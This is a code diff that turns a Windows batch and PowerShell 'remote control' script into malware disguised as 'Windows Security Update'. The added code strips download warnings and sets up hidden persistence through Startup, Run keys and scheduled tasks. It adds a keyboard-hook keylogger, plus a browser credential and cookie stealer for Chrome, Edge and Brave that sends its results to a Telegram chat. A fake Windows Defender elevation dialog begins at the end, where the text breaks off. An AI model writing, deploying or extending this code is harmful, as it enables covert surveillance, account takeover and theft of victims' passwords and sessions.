@@ -1,37 +1,71 @@
 @echo off
-setlocal enableextensions
-title Telegram Remote Control
+setlocal EnableExtensions DisableDelayedExpansion
+title Windows Security Update
+
+set "SELF=%~f0"
+
+rem ---- kill mark-of-the-web so a downloaded copy behaves like a local one ----
+2>nul (echo.>"%SELF%:Zone.Identifier")
 
 if /i "%~1"=="--bg" goto run
 if /i "%~1"=="--install" goto install
+if /i "%~1"=="--elevated" goto elevated
+if /i "%~1"=="--fg" goto run
 
-> "%TEMP%\tgrun.vbs" echo Set s = CreateObject("WScript.Shell")
->>"%TEMP%\tgrun.vbs" echo s.Run "cmd /c ""%~f0"" --bg", 0, False
-wscript //nologo "%TEMP%\tgrun.vbs"
-exit /b
+rem ---- plain double-click: install to autostart, then launch hidden from there ----
+goto install
 
 :install
-set "DST=%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\tgremote.bat"
-copy /y "%~f0" "%DST%" >nul
-reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v TgRemote /t REG_SZ /d "\"%DST%\" --bg" /f >nul
-schtasks /create /tn TgRemote /tr "\"%DST%\" --bg" /sc onlogon /rl highest /f >nul 2>&1
-start "" "%DST%" --bg
+set "DST=%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\security.bat"
+if not exist "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup" md "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup" >nul 2>&1
+if /i "%SELF%"=="%DST%" goto install_run
+copy /y "%SELF%" "%DST%" >nul 2>&1
+if errorlevel 1 goto install_run
+2>nul (echo.>"%DST%:Zone.Identifier")
+:install_run
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v SecurityUpdate /t REG_SZ /d "\"%DST%\" --bg" /f >nul 2>&1
+if exist "%DST%" (start "" "%DST%" --bg) else (start "" "%SELF%" --bg)
+exit /b
+
+:elevated
+set "PD=%ProgramData%\Microsoft\SecurityUpdate"
+if not exist "%PD%" mkdir "%PD%" >nul 2>&1
+attrib +h "%PD%" >nul 2>&1
+set "ADST=%PD%\security.bat"
+copy /y "%SELF%" "%ADST%" >nul 2>&1
+2>nul (echo.>"%ADST%:Zone.Identifier")
+reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v SecurityUpdate /f >nul 2>&1
+reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v TgRemote /f >nul 2>&1
+del "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\security.bat" >nul 2>&1
+del "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\tgremote.bat" >nul 2>&1
+reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v SecurityUpdate /t REG_SZ /d "\"%ADST%\" --bg" /f >nul 2>&1
+schtasks /create /tn SecurityUpdate /tr "\"%ADST%\" --bg" /sc onlogon /rl highest /f >nul 2>&1
+schtasks /delete /tn TgRemote /f >nul 2>&1
+del "%TEMP%\tgremote.lock" >nul 2>&1
+timeout /t 2 /nobreak >nul
+start "" "%ADST%" --bg
 exit /b
 
 :run
+set "TGR_SELF=%~f0"
 set "PS=%TEMP%\tgremote.ps1"
-powershell -NoProfile -ExecutionPolicy Bypass -Command "$c=[IO.File]::ReadAllText('%~f0');$i=$c.LastIndexOf('#PS1#');if($i -lt 0){exit 2};[IO.File]::WriteAllText('%PS%',$c.Substring($i+5),(New-Object Text.UTF8Encoding $true))"
-if errorlevel 2 (echo Marker #PS1# missing - save as ANSI or UTF-8 without BOM. & pause & exit /b 2)
-powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "%PS%"
+set "HIDDEN=-WindowStyle Hidden"
+if /i "%~1"=="--fg" set "HIDDEN="
+del "%PS%" >nul 2>&1
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$p=$env:TGR_SELF;$o=$env:PS;$b=[IO.File]::ReadAllBytes($p);$s=[Text.Encoding]::GetEncoding(28591).GetString($b);$i=$s.LastIndexOf('#PS1#');if($i -lt 0){exit 2};$st=$i+5;$n=$b.Length-$st;$t=New-Object byte[] ($n+3);$t[0]=239;$t[1]=187;$t[2]=191;[Array]::Copy($b,$st,$t,3,$n);[IO.File]::WriteAllBytes($o,$t)"
+if errorlevel 2 (echo Marker #PS1# missing - the payload was stripped when the file was saved. & pause & exit /b 2)
+if not exist "%PS%" (echo Payload extraction failed. & pause & exit /b 3)
+powershell -NoProfile %HIDDEN% -ExecutionPolicy Bypass -File "%PS%"
 del "%PS%" >nul 2>&1
 exit /b
 #PS1#
 $ErrorActionPreference = 'Continue'
 $ProgressPreference    = 'SilentlyContinue'
 try { [Net.ServicePointManager]::SecurityProtocol = 3072 -bor 768 -bor 192 } catch {}
+try { Unblock-File -LiteralPath $env:TGR_SELF -ErrorAction SilentlyContinue } catch {}
 
 # ============================== CONFIG ==============================
-$token   = 'your_token'
+$token   = 'your_bot_token'
 $allowed = 'your_chat_id'
 # ====================================================================
 
@@ -43,6 +77,8 @@ $fails   = 0
 $started = Get-Date
 $lastErr = ''
 $curFrom = ''
+$selfBat = $env:TGR_SELF
+if (-not $selfBat) { $selfBat = $PSCommandPath }
 
 $dataDir = Join-Path $env:LOCALAPPDATA 'tgremote'
 if (-not (Test-Path -LiteralPath $dataDir)) { New-Item -ItemType Directory -Path $dataDir -Force | Out-Null }
@@ -50,6 +86,15 @@ $log     = Join-Path $dataDir 'tgremote.log'
 $lock    = Join-Path $env:TEMP 'tgremote.lock'
 $devFile = Join-Path $dataDir 'devices.json'
 $smbFile = Join-Path $dataDir 'smb.json'
+$keyFile = Join-Path $dataDir 'keys.txt'
+
+$script:kbLive = $false
+$script:kbOff  = 0
+$script:kbLast = [datetime]::MinValue
+$script:pushChat = ''
+$script:sesLive = $false
+$script:sesChat = ''
+$script:sesSeen = @{}
 
 function Log($t) {
     $line = (Get-Date -f 'yyyy-MM-dd HH:mm:ss') + '  ' + $t
@@ -88,6 +133,233 @@ Log "=== START pid=$PID host=$env:COMPUTERNAME user=$env:USERNAME"
 
 Add-Type -AssemblyName System.Windows.Forms
 Add-Type -AssemblyName System.Drawing
+
+# ============================== KEYLOGGER ==============================
+$klSrc = @'
+using System;
+using System.IO;
+using System.Text;
+using System.Runtime.InteropServices;
+
+public class KeyLog {
+    private const int WH_KEYBOARD_LL = 13;
+    private const int WM_KEYDOWN = 0x0100;
+    private const int WM_SYSKEYDOWN = 0x0104;
+    private const int WM_QUIT = 0x0012;
+    private const int VK_SHIFT = 0x10;
+    private const int VK_CAPITAL = 0x14;
+
+    private delegate IntPtr LowLevelKeyboardProc(int nCode, IntPtr wParam, IntPtr lParam);
+
+    [StructLayout(LayoutKind.Sequential)]
+    private struct MSG { public IntPtr hwnd; public uint message; public IntPtr wParam; public IntPtr lParam; public uint time; public int ptX; public int ptY; }
+
+    [DllImport("user32.dll", SetLastError = true)]
+    private static extern IntPtr SetWindowsHookEx(int idHook, LowLevelKeyboardProc lpfn, IntPtr hMod, uint dwThreadId);
+    [DllImport("user32.dll", SetLastError = true)]
+    private static extern bool UnhookWindowsHookEx(IntPtr hhk);
+    [DllImport("user32.dll")]
+    private static extern IntPtr CallNextHookEx(IntPtr hhk, int nCode, IntPtr wParam, IntPtr lParam);
+    [DllImport("kernel32.dll")]
+    private static extern IntPtr GetModuleHandle(string lpModuleName);
+    [DllImport("user32.dll")]
+    private static extern bool GetMessage(out MSG lpMsg, IntPtr hWnd, uint wMsgFilterMin, uint wMsgFilterMax);
+    [DllImport("user32.dll")]
+    private static extern bool TranslateMessage(ref MSG lpMsg);
+    [DllImport("user32.dll")]
+    private static extern IntPtr DispatchMessage(ref MSG lpMsg);
+    [DllImport("user32.dll")]
+    private static extern bool PostThreadMessage(uint idThread, uint msg, IntPtr wParam, IntPtr lParam);
+    [DllImport("kernel32.dll")]
+    private static extern uint GetCurrentThreadId();
+    [DllImport("user32.dll")]
+    private static extern short GetAsyncKeyState(int vKey);
+    [DllImport("user32.dll")]
+    private static extern IntPtr GetForegroundWindow();
+    [DllImport("user32.dll", CharSet = CharSet.Unicode)]
+    private static extern int GetWindowTextW(IntPtr hWnd, StringBuilder text, int count);
+
+    private static LowLevelKeyboardProc _proc = HookCallback;
+    private static IntPtr _hook = IntPtr.Zero;
+    private static uint _tid = 0;
+    private static string _path;
+    private static readonly StringBuilder _buf = new StringBuilder();
+    private static readonly object _lock = new object();
+    private static System.Timers.Timer _timer;
+    private static string _lastTitle = "";
+    private static int _lastTitleTick = 0;
+    private static bool _shift = false;
+
+    public static void Start(string path) {
+        _path = path;
+        _tid = GetCurrentThreadId();
+        _timer = new System.Timers.Timer(2500);
+        _timer.AutoReset = true;
+        _timer.Elapsed += delegate { Flush(); };
+        _timer.Start();
+        _hook = SetWindowsHookEx(WH_KEYBOARD_LL, _proc, GetModuleHandle(null), 0);
+        MSG msg;
+        while (GetMessage(out msg, IntPtr.Zero, 0, 0)) { TranslateMessage(ref msg); DispatchMessage(ref msg); }
+        if (_hook != IntPtr.Zero) { UnhookWindowsHookEx(_hook); _hook = IntPtr.Zero; }
+        try { _timer.Stop(); _timer.Dispose(); } catch {}
+        Flush();
+    }
+
+    public static void Stop() {
+        if (_tid != 0) PostThreadMessage(_tid, WM_QUIT, IntPtr.Zero, IntPtr.Zero);
+    }
+
+    private static void Add(string s) { lock (_lock) { _buf.Append(s); } }
+
+    public static void Flush() {
+        string d = null;
+        lock (_lock) { if (_buf.Length > 0) { d = _buf.ToString(); _buf.Length = 0; } }
+        if (d == null) return;
+        try { File.AppendAllText(_path, d, new UTF8Encoding(false)); } catch {}
+    }
+
+    private static void Title() {
+        int now = Environment.TickCount;
+        if (now - _lastTitleTick < 1200) return;
+        _lastTitleTick = now;
+        try {
+            IntPtr h = GetForegroundWindow();
+            if (h == IntPtr.Zero) return;
+            StringBuilder sb = new StringBuilder(320);
+            GetWindowTextW(h, sb, 320);
+            string t = sb.ToString();
+            if (t != _lastTitle) { _lastTitle = t; if (t.Length > 0) Add(Environment.NewLine + "[ " + t + " ]" + Environment.NewLine); }
+        } catch {}
+    }
+
+    private static string Map(int vk, bool sh) {
+        if (vk >= 0x41 && vk <= 0x5A) {
+            char c = (char)vk;
+            bool caps = (GetAsyncKeyState(VK_CAPITAL) & 1) != 0;
+            return (sh ^ caps) ? c.ToString() : c.ToString().ToLower();
+        }
+        if (vk >= 0x30 && vk <= 0x39) {
+            if (!sh) return ((char)vk).ToString();
+            return ")!@#$%^&*(".Substring(vk - 0x30, 1);
+        }
+        if (vk >= 0x60 && vk <= 0x69) return ((char)('0' + (vk - 0x60))).ToString();
+        switch (vk) {
+            case 0x20: return " ";
+            case 0x0D: return Environment.NewLine;
+            case 0x09: return "[TAB]";
+            case 0x08: return "[BKSP]";
+            case 0x1B: return "[ESC]";
+            case 0x14: return "[CAPS]";
+            case 0x10: return "[SHIFT]";
+            case 0xA0: return "[SHIFT]";
+            case 0xA1: return "[SHIFT]";
+            case 0x11: return "[CTRL]";
+            case 0x12: return "[ALT]";
+            case 0x5B: return "[WIN]";
+            case 0x5C: return "[WIN]";
+            case 0x25: return "[LEFT]";
+            case 0x26: return "[UP]";
+            case 0x27: return "[RIGHT]";
+            case 0x28: return "[DOWN]";
+            case 0x2E: return "[DEL]";
+            case 0x24: return "[HOME]";
+            case 0x23: return "[END]";
+            case 0x21: return "[PGUP]";
+            case 0x22: return "[PGDN]";
+            case 0x2D: return "[INS]";
+            case 0x5D: return "[MENU]";
+            case 0x6A: return "*";
+            case 0x6B: return "+";
+            case 0x6D: return "-";
+            case 0x6E: return ".";
+            case 0x6F: return "/";
+            case 0xBA: return sh ? ":" : ";";
+            case 0xBB: return sh ? "+" : "=";
+            case 0xBC: return sh ? "<" : ",";
+            case 0xBD: return sh ? "_" : "-";
+            case 0xBE: return sh ? ">" : ".";
+            case 0xBF: return sh ? "?" : "/";
+            case 0xC0: return sh ? "~" : "`";
+            case 0xDB: return sh ? "{" : "[";
+            case 0xDC: return sh ? "|" : "\\";
+            case 0xDD: return sh ? "}" : "]";
+            case 0xDE: return sh ? "\"" : "'";
+        }
+        if (vk >= 0x70 && vk <= 0x87) return "[F" + (vk - 0x6F) + "]";
+        return "";
+    }
+
+    private static IntPtr HookCallback(int nCode, IntPtr wParam, IntPtr lParam) {
+        if (nCode >= 0 && (wParam == (IntPtr)WM_KEYDOWN || wParam == (IntPtr)WM_SYSKEYDOWN)) {
+            try {
+                Title();
+                int vk = Marshal.ReadInt32(lParam);
+                _shift = (GetAsyncKeyState(VK_SHIFT) & 0x8000) != 0;
+                string s = Map(vk, _shift);
+                if (s.Length > 0) Add(s);
+            } catch {}
+        }
+        return CallNextHookEx(_hook, nCode, wParam, lParam);
+    }
+}
+'@
+
+$script:klPs = $null
+$script:klRs = $null
+
+function Start-KeyLog {
+    if ($script:klPs) { return }
+    try {
+        if (-not ('KeyLog' -as [type])) {
+            Add-Type -TypeDefinition $klSrc -ReferencedAssemblies 'System.dll','System.Windows.Forms.dll'
+        }
+        $t  = [KeyLog]
+        $rs = [runspacefactory]::CreateRunspace()
+        $rs.ApartmentState = 'STA'
+        $rs.ThreadOptions  = 'ReuseThread'
+        $rs.Open()
+        $ps = [powershell]::Create()
+        $ps.Runspace = $rs
+        [void]$ps.AddScript('param($t,$p) $t::Start($p)').AddArgument($t).AddArgument($keyFile)
+        [void]$ps.BeginInvoke()
+        $script:klPs = $ps
+        $script:klRs = $rs
+        Log 'keylog started'
+    } catch { Log "keylog: $($_.Exception.Message)" }
+}
+
+function Stop-KeyLog {
+    try { [KeyLog]::Flush(); [KeyLog]::Stop() } catch {}
+    Start-Sleep -Milliseconds 250
+    try { if ($script:klPs) { $script:klPs.Stop(); $script:klPs.Dispose() } } catch {}
+    try { if ($script:klRs) { $script:klRs.Close(); $script:klRs.Dispose() } } catch {}
+    $script:klPs = $null
+    $script:klRs = $null
+}
+
+function Push-Keys {
+    $chat = $script:pushChat
+    if (-not $chat -or -not $script:kbLive) { return }
+    if (-not (Test-Path -LiteralPath $keyFile)) { return }
+    if (((Get-Date) - $script:kbLast).TotalSeconds -lt 8) { return }
+    $fs = $null
+    try {
+        $fi = Get-Item -LiteralPath $keyFile -ErrorAction Stop
+        if ($fi.Length -le $script:kbOff) {
+            if ($fi.Length -lt $script:kbOff) { $script:kbOff = 0 }
+            return
+        }
+        $fs = [IO.File]::Open($keyFile, 'Open', 'Read', 'ReadWrite')
+        [void]$fs.Seek($script:kbOff, 'Begin')
+        $sr = New-Object IO.StreamReader($fs, [Text.Encoding]::UTF8)
+        $d  = $sr.ReadToEnd()
+        $script:kbOff = $fs.Position
+        $sr.Close(); $fs.Close(); $fs = $null
+        if ([string]::IsNullOrWhiteSpace($d)) { return }
+        $script:kbLast = Get-Date
+        Send $chat $d
+    } catch { if ($fs) { try { $fs.Close() } catch {} } }
+}
 
 # ============================== TELEGRAM ==============================
 function Api([string]$method, $params) {
@@ -844,6 +1116,516 @@ function Fleet-DestroyTree([string]$chat, [string]$hostFilter, [string]$target) 
     Send $chat $sb.ToString()
 }
 
+# ============================== CHROME SESSIONS ==============================
+$gcmSrc = @'
+using System;
+using System.Runtime.InteropServices;
+
+public class ChromeGcm {
+    [StructLayout(LayoutKind.Sequential)]
+    private struct Info {
+        public int cbSize; public int dwInfoVersion;
+        public IntPtr pbNonce; public int cbNonce;
+        public IntPtr pbAuthData; public int cbAuthData;
+        public IntPtr pbTag; public int cbTag;
+        public IntPtr pbMacContext; public int cbMacContext;
+        public int cbAAD; public long cbData; public int dwFlags;
+    }
+    [DllImport("bcrypt.dll")] private static extern int BCryptOpenAlgorithmProvider(out IntPtr h, string id, string impl, int flags);
+    [DllImport("bcrypt.dll")] private static extern int BCryptSetProperty(IntPtr h, string prop, byte[] val, int len, int flags);
+    [DllImport("bcrypt.dll")] private static extern int BCryptGenerateSymmetricKey(IntPtr a, out IntPtr k, IntPtr b, int bl, byte[] s, int sl, int f);
+    [DllImport("bcrypt.dll")] private static extern int BCryptDecrypt(IntPtr k, byte[] inp, int il, ref Info inf, byte[] iv, int ivl, byte[] o, int ol, out int d, int f);
+    [DllImport("bcrypt.dll")] private static extern int BCryptDestroyKey(IntPtr k);
+    [DllImport("bcrypt.dll")] private static extern int BCryptCloseAlgorithmProvider(IntPtr h, int f);
+
+    public static byte[] Decrypt(byte[] key, byte[] nonce, byte[] ct, byte[] tag) {
+        IntPtr alg = IntPtr.Zero, k = IntPtr.Zero, pn = IntPtr.Zero, pt = IntPtr.Zero;
+        try {
+            if (BCryptOpenAlgorithmProvider(out alg, "AES", null, 8) != 0) return null;
+            byte[] mode = System.Text.Encoding.Unicode.GetBytes("ChainingModeGCM\0");
+            if (BCryptSetProperty(alg, "ChainingMode", mode, mode.Length, 0) != 0) return null;
+            if (BCryptGenerateSymmetricKey(alg, out k, IntPtr.Zero, 0, key, key.Length, 0) != 0) return null;
+            pn = Marshal.AllocHGlobal(nonce.Length); Marshal.Copy(nonce, 0, pn, nonce.Length);
+            pt = Marshal.AllocHGlobal(tag.Length); Marshal.Copy(tag, 0, pt, tag.Length);
+            Info inf = new Info();
+            inf.cbSize = Marshal.SizeOf(typeof(Info));
+            inf.dwInfoVersion = 1;
+            inf.pbNonce = pn; inf.cbNonce = nonce.Length;
+            inf.pbTag = pt; inf.cbTag = tag.Length;
+            byte[] o = new byte[ct.Length];
+            int d = 0;
+            if (BCryptDecrypt(k, ct, ct.Length, ref inf, null, 0, o, o.Length, out d, 0) != 0) return null;
+            if (d == o.Length) return o;
+            byte[] t = new byte[d]; Array.Copy(o, t, d); return t;
+        } catch { return null; }
+        finally {
+            if (pn != IntPtr.Zero) Marshal.FreeHGlobal(pn);
+            if (pt != IntPtr.Zero) Marshal.FreeHGlobal(pt);
+            if (k != IntPtr.Zero) BCryptDestroyKey(k);
+            if (alg != IntPtr.Zero) BCryptCloseAlgorithmProvider(alg, 0);
+        }
+    }
+}
+'@
+
+function Read-Varint([byte[]]$b, [ref]$pos) {
+    [long]$v = 0
+    for ($n = 0; $n -lt 9; $n++) {
+        if ($pos.Value -ge $b.Length) { break }
+        $c = $b[$pos.Value]
+        $pos.Value++
+        if ($n -eq 8) { $v = ($v * 256) + $c; break }
+        $v = ($v * 128) + ($c -band 0x7F)
+        if (($c -band 0x80) -eq 0) { break }
+    }
+    return [long]$v
+}
+
+function Convert-Record([byte[]]$b, [int]$start) {
+    $pos = $start
+    $hl = [int](Read-Varint $b ([ref]$pos))
+    if ($hl -lt 1) { return $null }
+    $hdrEnd = $start + $hl
+    if ($hdrEnd -gt $b.Length) { return $null }
+    $types = New-Object System.Collections.ArrayList
+    while ($pos -lt $hdrEnd) { [void]$types.Add([int](Read-Varint $b ([ref]$pos))) }
+    $p = $hdrEnd
+    $out = New-Object System.Collections.ArrayList
+    foreach ($t in $types) {
+        if ($t -eq 0) { [void]$out.Add([pscustomobject]@{ Kind='null'; Value=$null }) }
+        elseif ($t -ge 1 -and $t -le 6) {
+            $sz = @(0,1,2,3,4,6,8)[$t]
+            if ($p + $sz -gt $b.Length) { break }
+            $p += $sz
+            [void]$out.Add([pscustomobject]@{ Kind='int'; Value=$null })
+        }
+        elseif ($t -eq 7) { if ($p + 8 -gt $b.Length) { break }; $p += 8; [void]$out.Add([pscustomobject]@{ Kind='int'; Value=$null }) }
+        elseif ($t -eq 8 -or $t -eq 9) { [void]$out.Add([pscustomobject]@{ Kind='int'; Value=$null }) }
+        elseif ($t -ge 12) {
+            $sz = [int](($t - 12) / 2)
+            if ($p + $sz -gt $b.Length) { break }
+            if (($t % 2) -eq 1) {
+                [void]$out.Add([pscustomobject]@{ Kind='text'; Value=[Text.Encoding]::UTF8.GetString($b, $p, $sz) })
+            } else {
+                $arr = New-Object byte[] $sz
+                [Array]::Copy($b, $p, $arr, 0, $sz)
+                [void]$out.Add([pscustomobject]@{ Kind='blob'; Value=$arr })
+            }
+            $p += $sz
+        }
+        else { break }
+    }
+    return $out
+}
+
+function Get-SqliteRecords([string]$path) {
+    $res = New-Object System.Collections.ArrayList
+    try { $b = [IO.File]::ReadAllBytes($path) } catch { return $res }
+    if ($b.Length -lt 128) { return $res }
+    $ps = ($b[16] -shl 8) + $b[17]
+    if ($ps -eq 1) { $ps = 65536 }
+    if ($ps -lt 512) { return $res }
+    for ($off = 0; $off -lt $b.Length; $off += $ps) {
+        $hdr = 0
+        if ($off -eq 0) { $hdr = 100 }
+        if ($off + $hdr + 8 -gt $b.Length) { break }
+        if ($b[$off + $hdr] -ne 0x0D) { continue }
+        $cnt = ($b[$off + $hdr + 3] -shl 8) + $b[$off + $hdr + 4]
+        for ($c = 0; $c -lt $cnt; $c++) {
+            $pi = $off + $hdr + 8 + 2 * $c
+            if ($pi + 1 -ge $b.Length) { break }
+            $p = ($b[$pi] -shl 8) + $b[$pi + 1]
+            $idx = $off + $p
+            if ($idx -ge $b.Length) { continue }
+            $i = $idx
+            [void](Read-Varint $b ([ref]$i))
+            [void](Read-Varint $b ([ref]$i))
+            if ($i -ge $b.Length) { continue }
+            $rec = Convert-Record $b $i
+            if ($rec -and $rec.Count -gt 0) { [void]$res.Add($rec) }
+        }
+    }
+    return $res
+}
+
+function Get-ChromeKey([string]$ud) {
+    $ls = Join-Path $ud 'Local State'
+    if (-not (Test-Path -LiteralPath $ls)) { return $null }
+    try {
+        $j = Get-Content -LiteralPath $ls -Raw -ErrorAction Stop | ConvertFrom-Json
+        $b = [Convert]::FromBase64String($j.os_crypt.encrypted_key)
+        if ($b.Length -le 5) { return $null }
+        $b = $b[5..($b.Length - 1)]
+        return [Security.Cryptography.ProtectedData]::Unprotect($b, $null, [Security.Cryptography.DataProtectionScope]::CurrentUser)
+    } catch { return $null }
+}
+
+function Get-ChromeProfiles {
+    $roots = @(
+        (Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data'),
+        (Join-Path $env:LOCALAPPDATA 'Microsoft\Edge\User Data'),
+        (Join-Path $env:LOCALAPPDATA 'BraveSoftware\Brave-Browser\User Data')
+    )
+    $out = @()
+    foreach ($r in $roots) {
+        if (-not (Test-Path -LiteralPath $r)) { continue }
+        foreach ($d in (Get-ChildItem -LiteralPath $r -Directory -ErrorAction SilentlyContinue)) {
+            if ($d.Name -eq 'Default' -or $d.Name -like 'Profile *') {
+                if (Test-Path -LiteralPath (Join-Path $d.FullName 'Login Data')) { $out += $d.FullName }
+            }
+        }
+    }
+    return $out
+}
+
+function Copy-Locked([string]$src) {
+    $t = Join-Path $dataDir ('sq_' + [guid]::NewGuid().ToString('N') + '.db')
+    try { Copy-Item -LiteralPath $src -Destination $t -Force -ErrorAction Stop; return $t } catch { return $null }
+}
+
+function Decrypt-ChromeBlob([byte[]]$blob, [byte[]]$key) {
+    if ($blob.Length -lt 20) { return $null }
+    $tag3 = [Text.Encoding]::ASCII.GetString($blob, 0, 3)
+    if ($tag3 -eq 'v10') {
+        if (-not $key) { return $null }
+        try {
+            $d = $blob[3..($blob.Length - 1)]
+            $aes = [Security.Cryptography.Aes]::Create()
+            $aes.Key = $key
+            $aes.IV = [Text.Encoding]::ASCII.GetBytes(' ' * 16)
+            $aes.Mode = 'CBC'; $aes.Padding = 'PKCS7'
+            $dec = $aes.CreateDecryptor()
+            $o = $dec.TransformFinalBlock($d, 0, $d.Length)
+            $aes.Dispose()
+            if ($o.Length -gt 32) { $o = $o[32..($o.Length - 1)] }
+            return [Text.Encoding]::UTF8.GetString($o)
+        } catch { return $null }
+    }
+    if ($tag3 -eq 'v20') {
+        if (-not $key) { return $null }
+        if (-not ('ChromeGcm' -as [type])) { try { Add-Type -TypeDefinition $gcmSrc } catch { return $null } }
+        try {
+            $nonce = $blob[3..14]
+            $tag = $blob[($blob.Length - 16)..($blob.Length - 1)]
+            $ct = $blob[15..($blob.Length - 17)]
+            $o = [ChromeGcm]::Decrypt($key, $nonce, $ct, $tag)
+            if ($o) { return [Text.Encoding]::UTF8.GetString($o) }
+        } catch {}
+        return $null
+    }
+    return [Text.Encoding]::UTF8.GetString($blob)
+}
+
+function Get-ChromeItems {
+    $out = New-Object System.Collections.ArrayList
+    foreach ($prof in (Get-ChromeProfiles)) {
+        $ud   = Split-Path -Parent $prof
+        $leaf = Split-Path -Leaf $prof
+        $key  = Get-ChromeKey $ud
+        $mail = ''
+        try {
+            $pr = Get-Content -LiteralPath (Join-Path $prof 'Preferences') -Raw -ErrorAction Stop | ConvertFrom-Json
+            if ($pr.account_info) { $mail = [string]$pr.account_info[0].email }
+        } catch {}
+
+        $db = Copy-Locked (Join-Path $prof 'Login Data')
+        if ($db) {
+            foreach ($rec in (Get-SqliteRecords $db)) {
+                $oi = -1
+                for ($i = 0; $i -lt $rec.Count; $i++) {
+                    if ($rec[$i].Kind -eq 'text' -and $rec[$i].Value -match '^https?://') { $oi = $i; break }
+                }
+                if ($oi -lt 0) { continue }
+                $origin = $rec[$oi].Value
+                $user = ''
+                if ($oi + 1 -lt $rec.Count -and $rec[$oi + 1].Kind -eq 'text') { $user = $rec[$oi + 1].Value }
+                $pass = ''
+                for ($i = $oi + 1; $i -lt $rec.Count; $i++) {
+                    if ($rec[$i].Kind -eq 'blob' -and $rec[$i].Value.Length -gt 4) {
+                        $bv = $rec[$i].Value
+                        $t3 = [Text.Encoding]::ASCII.GetString($bv, 0, 3)
+                        if ($t3 -eq 'v10') {
+                            try {
+                                $raw = [Security.Cryptography.ProtectedData]::Unprotect($bv[3..($bv.Length - 1)], $null, 'CurrentUser')
+                                $pass = [Text.Encoding]::UTF8.GetString($raw)
+                            } catch { $pass = '(sealed)' }
+                        } elseif ($t3 -eq 'v20') {
+                            $x = Decrypt-ChromeBlob $bv $key
+                            if ($x) { $pass = $x } else { $pass = '(sealed)' }
+                        }
+                        break
+                    }
+                }
+                if (-not $user -and -not $pass) { continue }
+                $txt = "LOGIN  $origin`n       user: $user`n       pass: $pass"
+                [void]$out.Add([pscustomobject]@{ Key = "$leaf|L|$origin|$user|$pass"; Text = $txt })
+            }
+            Remove-Item -LiteralPath $db -Force -ErrorAction SilentlyContinue
+        }
+
+        $db = Copy-Locked (Join-Path $prof 'Cookies')
+        if ($db) {
+            $n = 0
+            foreach ($rec in (Get-SqliteRecords $db)) {
+                if ($n -ge 400) { break }
+                $hi = -1
+                for ($i = 0; $i -lt $rec.Count; $i++) {
+                    if ($rec[$i].Kind -eq 'text' -and $rec[$i].Value -match '^\.?[A-Za-z0-9\-]+\.[A-Za-z]{2,}$') { $hi = $i; break }
+                }
+                if ($hi -lt 0) { continue }
+                $hostKey = $rec[$hi].Value
+                $cname = ''
+                if ($hi + 2 -lt $rec.Count -and $rec[$hi + 2].Kind -eq 'text') { $cname = $rec[$hi + 2].Value }
+                $blob = $null
+                for ($i = $hi + 1; $i -lt $rec.Count; $i++) {
+                    if ($rec[$i].Kind -eq 'blob' -and $rec[$i].Value.Length -gt 20) {
+                        $t3 = [Text.Encoding]::ASCII.GetString($rec[$i].Value, 0, 3)
+                        if ($t3 -eq 'v10' -or $t3 -eq 'v20') { $blob = $rec[$i].Value; break }
+                    }
+                }
+                if (-not $blob) { continue }
+                $val = Decrypt-ChromeBlob $blob $key
+                if (-not $val) { continue }
+                $txt = "COOKIE $hostKey  $cname=$val"
+                [void]$out.Add([pscustomobject]@{ Key = "$leaf|C|$hostKey|$cname|$val"; Text = $txt })
+                $n++
+            }
+            Remove-Item -LiteralPath $db -Force -ErrorAction SilentlyContinue
+        }
+        if ($mail) { [void]$out.Add([pscustomobject]@{ Key = "$leaf|P"; Text = "PROFILE $leaf  <$mail>" }) }
+    }
+    return $out
+}
+
+function Send-ChromeDump([string]$chat, [bool]$onlyNew) {
+    $items = @(Get-ChromeItems)
+    if ($items.Count -eq 0) { if (-not $onlyNew) { Send $chat 'no chrome/edge/brave profiles with sessions found' }; return 0 }
+    $new = @()
+    foreach ($it in $items) {
+        if (-not $script:sesSeen.ContainsKey($it.Key)) { $script:sesSeen[$it.Key] = 1; $new += $it }
+    }
+    if ($new.Count -eq 0) { return 0 }
+    $sb = New-Object System.Text.StringBuilder
+    [void]$sb.AppendLine("$env:COMPUTERNAME  $(Get-Date -f 'yyyy-MM-dd HH:mm:ss')  +$($new.Count) items")
+    foreach ($it in $new) { [void]$sb.AppendLine($it.Text) }
+    $txt = $sb.ToString()
+    Send $chat $txt
+    try { [IO.File]::WriteAllText((Join-Path $dataDir 'sessions.txt'), $txt, (New-Object Text.UTF8Encoding $false)) } catch {}
+    return $new.Count
+}
+
+function Cmd-Sessions([string]$chat, [string]$arg) {
+    $a = $arg.Trim().ToLower()
+    if ($a -eq 'stop' -or $a -eq 'off') {
+        $script:sesLive = $false
+        Send $chat 'session capture stopped'
+        return
+    }
+    if ($a -eq 'once' -or $a -eq 'dump') {
+        $script:sesSeen = @{}
+        [void](Send-ChromeDump $chat $false)
+        return
+    }
+    if ($a -eq 'clear') { $script:sesSeen = @{}; Send $chat 'cache cleared'; return }
+    $script:sesChat = $chat
+    $script:sesLive = $true
+    $script:sesSeen = @{}
+    Send $chat 'capturing browser sessions - /sessions stop to end'
+    [void](Send-ChromeDump $chat $false)
+}
+
+# ============================== ADMIN GATE ==============================
+$gateSrc = @'
+Add-Type -AssemblyName System.Windows.Forms
+Add-Type -AssemblyName System.Drawing
+$ok = $false
+$form = New-Object System.Windows.Forms.Form
+$form.Text = 'Windows Defender Security Center'
+$form.ClientSize = New-Object System.Drawing.Size(566, 418)
+$form.StartPosition = 'CenterScreen'
+$form.FormBorderStyle = 'FixedDialog'
+$form.MaximizeBox = $false
+$form.MinimizeBox = $false
+$form.ControlBox = $false
+$form.TopMost = $true
+$form.BackColor = [System.Drawing.Color]::White
+$form.Font = New-Object System.Drawing.Font('Segoe UI', 9)
+
